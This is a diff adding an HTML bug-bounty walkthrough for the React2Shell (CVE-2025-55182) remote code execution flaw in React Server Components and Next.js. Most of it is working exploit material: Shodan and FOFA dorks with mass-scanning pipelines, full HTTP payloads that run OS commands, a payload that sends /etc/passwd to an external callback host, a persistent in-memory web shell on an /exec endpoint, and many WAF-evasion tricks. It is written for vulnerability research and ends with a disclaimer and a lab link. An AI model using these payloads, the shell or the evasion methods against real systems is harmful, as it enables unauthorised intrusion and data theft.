@@ -1,0 +1,757 @@
+<!doctype html>
+<html>
+  <head>
+    <title>
+      From Recon to RCE: Hunting React2Shell (CVE-2025–55182) for Bug Bounties
+    </title>
+    <style>
+      body {
+        font-family: "Georgia", serif;
+        line-height: 1.6;
+        color: #333;
+        max-width: 740px;
+        margin: 0 auto;
+        padding: 20px;
+      }
+
+      h1 {
+        font-size: 40px;
+        line-height: 48px;
+        font-weight: 700;
+        margin-bottom: 10px;
+        color: #000;
+      }
+
+      .subtitle {
+        font-size: 22px;
+        line-height: 28px;
+        color: #757575;
+        font-weight: 400;
+        margin-bottom: 30px;
+      }
+
+      h2 {
+        font-size: 28px;
+        margin-top: 40px;
+        margin-bottom: 15px;
+        font-weight: 700;
+        color: #000;
+      }
+
+      h3 {
+        font-size: 20px;
+        margin-top: 30px;
+        margin-bottom: 10px;
+        font-weight: 700;
+        color: #000;
+      }
+
+      p {
+        margin-bottom: 20px;
+        font-size: 18px;
+        line-height: 32px;
+      }
+
+      code,
+      pre {
+        font-family: "Courier New", monospace;
+        background-color: #f6f6f6;
+        padding: 2px 4px;
+        border-radius: 3px;
+        font-size: 16px;
+      }
+
+      pre {
+        padding: 15px;
+        overflow-x: auto;
+        margin: 20px 0;
+        line-height: 1.5;
+        white-space: pre-wrap;
+        border-left: 3px solid #00ab6b;
+      }
+
+      ul,
+      ol {
+        margin-bottom: 20px;
+        padding-left: 30px;
+      }
+
+      li {
+        margin-bottom: 8px;
+        font-size: 18px;
+        line-height: 32px;
+      }
+
+      a {
+        color: #00ab6b;
+        text-decoration: none;
+      }
+
+      a:hover {
+        text-decoration: underline;
+      }
+
+      blockquote {
+        border-left: 3px solid #00ab6b;
+        padding-left: 20px;
+        margin: 25px 0;
+        font-style: italic;
+        color: #555;
+      }
+
+      hr {
+        border: none;
+        height: 1px;
+        background-color: #e6e6e6;
+        margin: 40px 0;
+      }
+
+      .disclaimer {
+        background-color: #f9f9f9;
+        border-left: 4px solid #ff6b6b;
+        padding: 15px;
+        margin-top: 40px;
+        font-size: 16px;
+        color: #666;
+      }
+
+      .section-divider {
+        text-align: center;
+        margin: 40px 0;
+        color: #999;
+      }
+
+      .highlight-box {
+        background-color: #f8f9fa;
+        border-left: 4px solid #00ab6b;
+        padding: 15px;
+        margin: 20px 0;
+      }
+    </style>
+  </head>
+  <body>
+    <h1>
+      From Recon to RCE: Hunting React2Shell (CVE-2025–55182) for Bug Bounties
+    </h1>
+    <p class="subtitle">
+      A step-by-step walkthrough covering discovery, validation and real-world
+      exploitation in React and Next.js applications
+    </p>
+
+    <hr />
+
+    <h2>Introduction</h2>
+    <p>
+      CVE-2025–55182 is a critical security vulnerability affecting applications
+      built with React Server Components (RSC), particularly those using Next.js
+      with the App Router. Due to its high impact and low exploitation effort,
+      it carries the maximum CVSS score of 10.0. In this guide, I will explain
+      how this vulnerability works, show practical methods to identify affected
+      targets and demonstrate both manual and automated approaches for testing
+      CVE-2025–55182 safely and effectively.
+    </p>
+
+    <h2>How Does It Work?</h2>
+    <p>
+      The root of the issue is a flaw in how the server handles data in the
+      "Flight" protocol, which is the communication method for React Server
+      Components.
+    </p>
+
+    <ol>
+      <li>
+        <strong>React Server Components (RSC):</strong> This is a feature
+        designed to speed up web applications by letting parts of the user
+        interface (components) render on the server instead of the user's
+        browser.
+      </li>
+      <li>
+        <strong>The Flaw (Insecure Deserialization):</strong> When data travels
+        between the client (browser) and the server using the Flight protocol,
+        the server needs to "decode" or deserialize the incoming message. The
+        vulnerability occurs because the server is too trusting of this incoming
+        data. An attacker can send a maliciously structured data package that,
+        when decoded by the server, tricks the application logic into running
+        arbitrary JavaScript code on the server itself.
+      </li>
+    </ol>
+
+    <p>
+      In simple terms, the server expects a normal message, but instead it
+      processes a crafted payload that triggers command execution on the system.
+    </p>
+
+    <h2>What is the Core Problem?</h2>
+    <p>
+      The vulnerability is categorized as Unauthenticated Remote Code Execution
+      (RCE). This means:
+    </p>
+
+    <div class="highlight-box">
+      <p>
+        <strong>Remote Code Execution (RCE):</strong> An attacker can trick the
+        server into running their own unauthorized code or commands. This allows
+        them to take full control of the server, potentially stealing data,
+        installing malware like cryptominers, or causing other significant
+        damage.
+      </p>
+
+      <p>
+        <strong>Unauthenticated:</strong> The attacker doesn't need a username,
+        password or any kind of access to the application to carry out the
+        attack. They just need to send a specially crafted request to the
+        public-facing server.
+      </p>
+    </div>
+
+    <h2>Affected Components and Versions</h2>
+    <p>
+      According to the official advisory, affected React components are listed
+      below.
+    </p>
+
+    <pre>
+Library: react-server-dom-parcel
+Vulnerable Versions: 19.0, 19.1.0, 19.1.1, 19.2.0
+Patched Versions: 19.0.1, 19.1.2, 19.2.1
+
+Library: react-server-dom-webpack
+Vulnerable Versions: 19.0, 19.1.0, 19.1.1, 19.2.0
+Patched Versions: 19.0.1, 19.1.2, 19.2.1
+
+Library: react-server-dom-turbopack
+Vulnerable Versions: 19.0, 19.1.0, 19.1.1, 19.2.0
+Patched Versions: 19.0.1, 19.1.2, 19.2.1
+</pre
+    >
+
+    <h2>Target Discovery Using Search Engine Dorks</h2>
+    <p>
+      The fastest way to scale your hunting is to use asset discovery platforms
+      like Shodan, ZoomEye and FOFA. They help you quickly find applications
+      running React or Next.js that could be vulnerable.
+    </p>
+
+    <pre>
+Shodan
+http.component:"next.js,react"
+http.component:"Next.js"
+
+Shodan Cli Dork
+shodan search "X-Powered-By: Next.js" --fields ip_str,port,hostnames | awk '{print "https://"$1":"$2}' | httpx -silent | anew shodan_nextjs.txt
+
+ZoomEye
+http.body="react.production.min.js" || http.body="React.createElement(" || app="React Router" || app="React.js"
+vul.cve="CVE-2025-55182"
+
+FOFA
+app="NEXT.JS" || app="React.js"
+
+# Note:
+If you're checking a specific target, include the hostname in your dork so the results stay limited to that domain only.
+
+</pre
+    >
+
+    <p>
+      Once you have a list of target domains from dorks or tools like Subfinder,
+      run a Nuclei scan against them to quickly spot potentially vulnerable
+      hosts.
+    </p>
+
+    <pre>
+echo domain.com | nuclei -t nuclei-templates/http/cves/2025/CVE-2025-55182.yaml
+cat domains.txt | nuclei -t nuclei-templates/http/cves/2025/CVE-2025-55182.yaml
+</pre
+    >
+
+    <pre>
+subfinder -d domain.com -all | nuclei -t nuclei-templates/http/cves/2025/CVE-2025-55182.yaml -c 30 
+subfinder -dL domains.txt -all | nuclei -t nuclei-templates/http/cves/2025/CVE-2025-55182.yaml -c 30
+cat domains.txt | httpx-toolkit -silent -sc -td | grep -Ei "Next\.js|React"
+cat domains.txt | httpx-toolkit -silent -sc -td | grep -Ei "Next\.js|React" | awk '{print $1}' | nuclei -t CVE-2025-55182.yaml
+</pre
+    >
+
+    <h2>Quick Validation Using a Browser Extension</h2>
+    <p>
+      Next, use this browser extension; it will automatically detect if the site
+      is affected by this CVE. From here, you can probe the target and even
+      execute OS commands directly.
+    </p>
+
+    <ul>
+      <li>Open a target domain</li>
+      <li>The extension immediately checks if the site is vulnerable</li>
+      <li>If exploitable, you can directly execute OS commands</li>
+    </ul>
+
+    <p>
+      <a href="https://github.com/mrknow001/RSC_Detector"
+        >https://github.com/mrknow001/RSC_Detector</a
+      >
+    </p>
+
+    <h2>Manual Exploitation Using Burp Suite</h2>
+    <p>
+      Now, let's move on to manual testing. This approach gives stronger proof
+      and a clearer understanding of how the vulnerability actually behaves.
+      Using Burp Suite, we can intercept and modify requests to experiment with
+      different exploitation techniques. We will go through each technique one
+      by one to see how it works in practice.
+    </p>
+
+    <h3>Command Execution Output In Response Body</h3>
+    <p>
+      In this method, the command's output is reflected directly in the HTTP
+      response. This offers clear, high-confidence confirmation of RCE and makes
+      strong, straightforward evidence for reports.
+    </p>
+
+    <pre>
+POST / HTTP/1.1
+Host: target.com
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/60.0.3112.113 Safari/537.36 Assetnote/1.0.0
+Next-Action: x
+X-Nextjs-Request-Id: b5dce965
+Content-Type: multipart/form-data; boundary=----WebKitFormBoundaryx8jO2oVc6SWP3Sad
+X-Nextjs-Html-Request-Id: SSTMXm7OJ_g0Ncx6jpQt9
+Content-Length: 740
+
+------WebKitFormBoundaryx8jO2oVc6SWP3Sad
+Content-Disposition: form-data; name="0"
+
+{
+  "then": "$1:__proto__:then",
+  "status": "resolved_model",
+  "reason": -1,
+  "value": "{\"then\":\"$B1337\"}",
+  "_response": {
+    "_prefix": "var res=process.mainModule.require('child_process').execSync('id',{'timeout':5000}).toString().trim();;throw Object.assign(new Error('NEXT_REDIRECT'), {digest:`${res}`});",
+    "_chunks": "$Q2",
+    "_formData": {
+      "get": "$1:constructor:constructor"
+    }
+  }
+}
+------WebKitFormBoundaryx8jO2oVc6SWP3Sad
+Content-Disposition: form-data; name="1"
+
+"$@0"
+------WebKitFormBoundaryx8jO2oVc6SWP3Sad
+Content-Disposition: form-data; name="2"
+
+[]
+------WebKitFormBoundaryx8jO2oVc6SWP3Sad--
+</pre
+    >
+
+    <h3>Command Execution Output in Response Header</h3>
+    <p>
+      In more restrictive environments where response bodies are filtered or
+      sanitized, command output can still leak through custom HTTP headers. This
+      approach is useful when traditional output channels are blocked and still
+      provides reliable evidence of execution.
+    </p>
+
+    <pre>
+POST / HTTP/1.1
+Host: target.com
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/60.0.3112.113 Safari/537.36 Assetnote/1.0.0
+Accept-Encoding: gzip, deflate, br
+Accept: */*
+Connection: keep-alive
+Next-Action: x
+X-Nextjs-Request-Id: b5dce965
+Content-Type: multipart/form-data; boundary=----WebKitFormBoundaryx8jO2oVc6SWP3Sad
+X-Nextjs-Html-Request-Id: SSTMXm7OJ_g0Ncx6jpQt9
+Content-Length: 689
+
+------WebKitFormBoundaryx8jO2oVc6SWP3Sad
+Content-Disposition: form-data; name="0"
+
+{"then":"$1:__proto__:then","status":"resolved_model","reason":-1,"value":"{\"then\":\"$B1337\"}","_response":{"_prefix":"var res=process.mainModule.require('child_process').execSync('id').toString().trim();;throw Object.assign(new Error('NEXT_REDIRECT'),{digest: `NEXT\_REDIRECT;push;/login?a=${res};307;`});","_chunks":"$Q2","_formData":{"get":"$1:constructor:constructor"}}}
+------WebKitFormBoundaryx8jO2oVc6SWP3Sad
+Content-Disposition: form-data; name="1"
+
+"$@0"
+------WebKitFormBoundaryx8jO2oVc6SWP3Sad
+Content-Disposition: form-data; name="2"
+
+[]
+------WebKitFormBoundaryx8jO2oVc6SWP3Sad--
+</pre
+    >
+
+    <h3>Launching a Calculator</h3>
+    <p>
+      This payload demonstrates code execution visually by launching a
+      Calculator application. It is intended for local or lab environments only
+      and should never be used against production systems.
+    </p>
+
+    <pre>
+POST / HTTP/1.1
+Host: target.com
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/60.0.3112.113 Safari/537.36 Assetnote/1.0.0
+Next-Action: x
+X-Nextjs-Request-Id: b5dce965
+Content-Type: multipart/form-data; boundary=----WebKitFormBoundaryx8jO2oVc6SWP3Sad
+X-Nextjs-Html-Request-Id: SSTMXm7OJ_g0Ncx6jpQt9
+Content-Length: 578
+
+------WebKitFormBoundaryx8jO2oVc6SWP3Sad
+Content-Disposition: form-data; name="0"
+
+{"then":"$1:__proto__:then","status":"resolved_model","reason":-1,"value":"{\"then\":\"$B1337\"}","_response":{"_prefix":"process.mainModule.require('child_process').execSync('open -a Calculator');","_chunks":"$Q2","_formData":{"get":"$1:constructor:constructor"}}}
+------WebKitFormBoundaryx8jO2oVc6SWP3Sad
+Content-Disposition: form-data; name="1"
+
+"$@0"
+------WebKitFormBoundaryx8jO2oVc6SWP3Sad
+Content-Disposition: form-data; name="2"
+
+[]
+------WebKitFormBoundaryx8jO2oVc6SWP3Sad--
+</pre
+    >
+
+    <h3>Out-of-Band / DNS Interaction Payloads</h3>
+    <p>
+      Out-of-band techniques are critical when direct output is unavailable
+      useful for:
+    </p>
+
+    <ul>
+      <li>Confirming blind exploitation</li>
+      <li>Proving SSRF behavior</li>
+      <li>Strengthening reports where direct output is blocked</li>
+    </ul>
+
+    <p>
+      <strong
+        >Make sure to Replace the domain below with your Burp Collaborator /
+        OAST domain.</strong
+      >
+    </p>
+
+    <h4>Trigger an Outbound HTTP Request</h4>
+    <p>
+      Triggering an outbound request from the server allows you to confirm
+      command execution by observing callbacks on your Burp Collaborator or OAST
+      server.
+    </p>
+
+    <pre>
+{"then":"$1:__proto__:then","status":"resolved_model","reason":-1,"value":"{\"then\":\"$B1337\"}","_response":{"_prefix":"process.mainModule.require('https').get('https://an1cuzsce8cmffflh8grs1u5uw0nodc2.oastify.com/test');","_chunks":"$Q2","_formData":{"get":"$1:constructor:constructor"}}}
+</pre
+    >
+
+    <h4>Exfiltrate /etc/passwd via HTTP POST</h4>
+    <p>
+      This demonstrates real data exposure by sending file contents to an
+      external endpoint. Callbacks and extracted data can be viewed directly in
+      the Collaborator client.
+    </p>
+
+    <pre>
+{"then":"$1:__proto__:then","status":"resolved_model","reason":-1,"value":"{\"then\":\"$B1337\"}","_response":{"_prefix":"process.mainModule.require('https').request({hostname:'an1cuzsce8cmffflh8grs1u5uw0nodc2.oastify.com',path:'/test',method:'POST'}).end(process.mainModule.require('fs').readFileSync('/etc/passwd'));","_chunks":"$Q2","_formData":{"get":"$1:constructor:constructor"}}}
+</pre
+    >
+
+    <h3>Runtime Memory Shell (Advanced Technique)</h3>
+    <p>
+      This chain allows an attacker to inject a runtime-only command execution
+      on the "slash-exec" endpoint into the Node.js HTTP server for as long as
+      the affected process remains alive.
+    </p>
+
+    <h4>Payload to Create the In-Memory Shell</h4>
+    <pre>
+POST / HTTP/1.1
+Host: target.com
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/60.0.3112.113 Safari/537.36 Assetnote/1.0.0
+Accept-Encoding: gzip, deflate, br
+Accept: */*
+Connection: keep-alive
+Next-Action: x
+X-Nextjs-Request-Id: b5dce965
+Content-Type: multipart/form-data; boundary=----WebKitFormBoundaryx8jO2oVc6SWP3Sad
+X-Nextjs-Html-Request-Id: SSTMXm7OJ_g0Ncx6jpQt9
+Content-Length: 1176
+
+------WebKitFormBoundaryx8jO2oVc6SWP3Sad
+Content-Disposition: form-data; name="0"
+
+{
+  "then": "$1:__proto__:then",
+  "status": "resolved_model",
+  "reason": -1,
+  "value": "{\"then\":\"$B1337\"}",
+  "_response": {
+    "_prefix": "(async()=>{const http=await import('node:http');const url=await import('node:url');const cp=await import('node:child_process');const o=http.Server.prototype.emit;http.Server.prototype.emit=function(e,...a){if(e==='request'){const[r,s]=a;const p=url.parse(r.url,true);if(p.pathname==='/exec'){const cmd=p.query.cmd;if(!cmd){s.writeHead(400);s.end('cmd parameter required');return true;}try{s.writeHead(200,{'Content-Type':'application/json'});s.end(cp.execSync(cmd,{encoding:'utf8',stdio:'pipe'}));}catch(e){s.writeHead(500);s.end('Error: '+e.message);}return true;}}return o.apply(this,arguments);};})();",
+    "_chunks": "$Q2",
+    "_formData": {
+      "get": "$1:constructor:constructor"
+    }
+  }
+}
+
+------WebKitFormBoundaryx8jO2oVc6SWP3Sad
+Content-Disposition: form-data; name="1"
+
+"$@0"
+------WebKitFormBoundaryx8jO2oVc6SWP3Sad
+Content-Disposition: form-data; name="2"
+
+[]
+------WebKitFormBoundaryx8jO2oVc6SWP3Sad--
+</pre
+    >
+
+    <h4>Trigger Command Execution</h4>
+    <p>
+      To trigger the command execution, simply send a request to the injected
+      endpoint. For example:
+    </p>
+
+    <pre>
+curl "http://target.com/exec?cmd=ls+-l"
+</pre
+    >
+
+    <p>
+      You can also access this directly in the browser itself and simply run any
+      OS command from there.
+    </p>
+
+    <h3>Using Burp Suite Active Scan</h3>
+    <p>
+      You can also use Burp Suite to scan for this CVE by running an Active Scan
+      on the target. Since support was added recently. This helps quickly check
+      if the application is vulnerable before doing manual testing.
+    </p>
+
+    <h2>Useful WAF Bypass Techniques for React2Shell</h2>
+    <p>
+      This section highlights commonly observed WAF bypass techniques used
+      during React2Shell exploitation. These methods help evade signature-based
+      filtering and request inspection by altering payload structure, encoding
+      and transport behavior, and should be tested carefully depending on the
+      target's protection stack.
+    </p>
+
+    <h3>WAF Bypass with Unicode Encoding</h3>
+    <pre>
+# encode sensitive keywords using unicode escapes
+encoded = "\\u0063\\u006f\\u006e\\u0073\\u0074\\u0072\\u0075\\u0063\\u0074\\u006f\\u0072"
+payload = f'{{"then":"$1:__proto__:then","_response":{{"_prefix":"x","_formData":{{"get":"$1:{encoded}:{encoded}"}}}}}}'
+</pre
+    >
+
+    <h3>WAF Bypass with Chunked Transfer Encoding</h3>
+    <pre>
+headers = {
+    "Transfer-Encoding": "chunked",
+    "Content-Type": "multipart/form-data; boundary=----WebKitFormBoundary"
+}
+# send the payload in small chunks to evade inspection
+</pre
+    >
+
+    <h3>LF-only Line Ending Bypass (Experimental)</h3>
+    <pre>
+--boundary\n
+Content-Disposition: form-data; name="0"\n
+\n
+{payload}\n
+</pre
+    >
+
+    <h3>Enable All Stable Bypasses (Combined Effect)</h3>
+    <pre>
+Content-Type: multipart/form-data; boundary= randomized_boundary ; charset=utf-16le
+</pre
+    >
+
+    <pre>
+{
+  "junk_padding": "AAAA...(128KB+)",
+  "action123": "noise",
+  "then": "$1:__proto__:then",
+  "_response": {
+    "_formData": {
+      "get": "$1:constructor:constructor"
+    }
+  }
+}
+</pre
+    >
+
+    <h3>Oversized Payload (AWS WAF Bypass)</h3>
+    <pre>
+# push malicious data outside the WAF inspection window
+padding = "A" * 66000
+payload = {
+    "padding": padding,
+    "0": '{"malicious":"payload"}',
+    "1": "$@0",
+    "2": "[]"
+}
+</pre
+    >
+
+    <h3>JSON Property Order Variation</h3>
+    <pre>
+{"then":"...","_response":{...}}
+{"_response":{...},"then":"..."}
+</pre
+    >
+
+    <h3>Alternate Content-Type Confusion</h3>
+    <pre>
+Content-Type: application/json
+Content-Type: text/plain
+Content-Type: application/octet-stream
+</pre
+    >
+
+    <h3>Multipart Boundary Manipulation</h3>
+    <pre>
+Content-Type: multipart/form-data; boundary=----randomBoundary123
+# change boundary value on every request
+</pre
+    >
+
+    <h3>HTTP Parameter Pollution Bypass</h3>
+    <pre>
+{
+  "action123": "randomdata",
+  "mode456": "test",
+  "callback789": "ignore",
+  "0": "{malicious_payload}",
+  "1": "$@0",
+  "2": []
+}
+</pre
+    >
+
+    <h3>Header Case Variation Bypass</h3>
+    <pre>
+Next-Action: x
+next-action: x
+NEXT-ACTION: x
+cOnTeNt-dIsPoSiTiOn: form-data; name="0"
+nExT-aCtIoN: rce
+</pre
+    >
+
+    <h3>Indirect Command Execution</h3>
+    <pre>
+require("child_process")["ex"+"ec"]("id")
+</pre
+    >
+
+    <h3>Nested / Deep JSON Objects</h3>
+    <pre>
+{"a":{"b":{"c":{"then":"payload"}}}}
+</pre
+    >
+
+    <h3>Out-of-Band Payloads (Blind Bypass)</h3>
+    <pre>
+curl http://attacker.oast.site/`whoami`
+</pre
+    >
+
+    <h3>WAF Bypass with UTF-16LE Charset</h3>
+    <pre>
+Content-Type: multipart/form-data; boundary=----WebKitFormBoundaryx8jO2oVc6SWP3Sad; charset=utf-16le
+</pre
+    >
+
+    <pre>
+{
+  "then": "$1:__proto__:then",
+  "status": "resolved_model",
+  "reason": -1,
+  "value": "{\"then\":\"$B1337\"}",
+  "_response": {
+    "_prefix": "process.mainModule.require('child_process').execSync('id').toString()",
+    "_chunks": "$Q2",
+    "_formData": {
+      "get": "$1:constructor:constructor"
+    }
+  }
+}
+</pre
+    >
+
+    <h3>WAF Bypass with Junk Data Padding</h3>
+    <pre>
+{
+  "random_padding_param": "AAAAAA... (128KB+ random junk data)",
+  "0": "{\"then\":\"$1:__proto__:then\",\"status\":\"resolved_model\",\"reason\":-1,\"value\":\"{\\\"then\\\":\\\"$B1337\\\"}\"}",
+  "1": "$@0",
+  "2": []
+}
+</pre
+    >
+
+    <h3>Combined WAF Bypass (UTF-16LE + Junk Padding)</h3>
+    <pre>
+Content-Type: multipart/form-data; boundary=----WebKitFormBoundaryx8jO2oVc6SWP3Sad; charset=utf-16le
+</pre
+    >
+
+    <pre>
+{
+  "random_padding_param": "AAAAAA... (128KB+ junk to push payload past WAF inspection)",
+  "then": "$1:__proto__:then",
+  "_response": {
+    "_prefix": "process.mainModule.require('child_process').execSync('id').toString()",
+    "_chunks": "$Q2",
+    "_formData": {
+      "get": "$1:constructor:constructor"
+    }
+  }
+}
+</pre
+    >
+
+    <h2>Practice in a Local Environment</h2>
+    <p>
+      You can also practice CVE-2025–55182 in a safe local environment using a
+      dedicated TryHackMe lab. It provides a vulnerable React and Next.js setup
+      so you can test exploitation techniques, payloads and validation methods
+      without touching real-world or production targets.
+    </p>
+
+    <p>
+      <a href="https://tryhackme.com/room/react2shellcve202555182"
+        >https://tryhackme.com/room/react2shellcve202555182</a
+      >
+    </p>
+
+    <h2>Conclusion</h2>
+    <p>
+      React2Shell shows how quickly simple recon can turn into full command
+      execution when a vulnerability is overlooked. By following a structured
+      approach and validating findings carefully, you can identify real-world
+      issues and produce clear, high-impact bug bounty reports. Always test
+      responsibly and keep exploitation minimal.
+    </p>
+
+    <div class="disclaimer">
+      <h3>Disclaimer</h3>
+      <p>
+        <strong
+          >The content provided in this article is for educational and
+          informational purposes only.</strong
+        >
+        Always ensure you have proper authorization before conducting security
+        assessments. Use this information responsibly.
+      </p>
+    </div>
+  </body>
+</html>
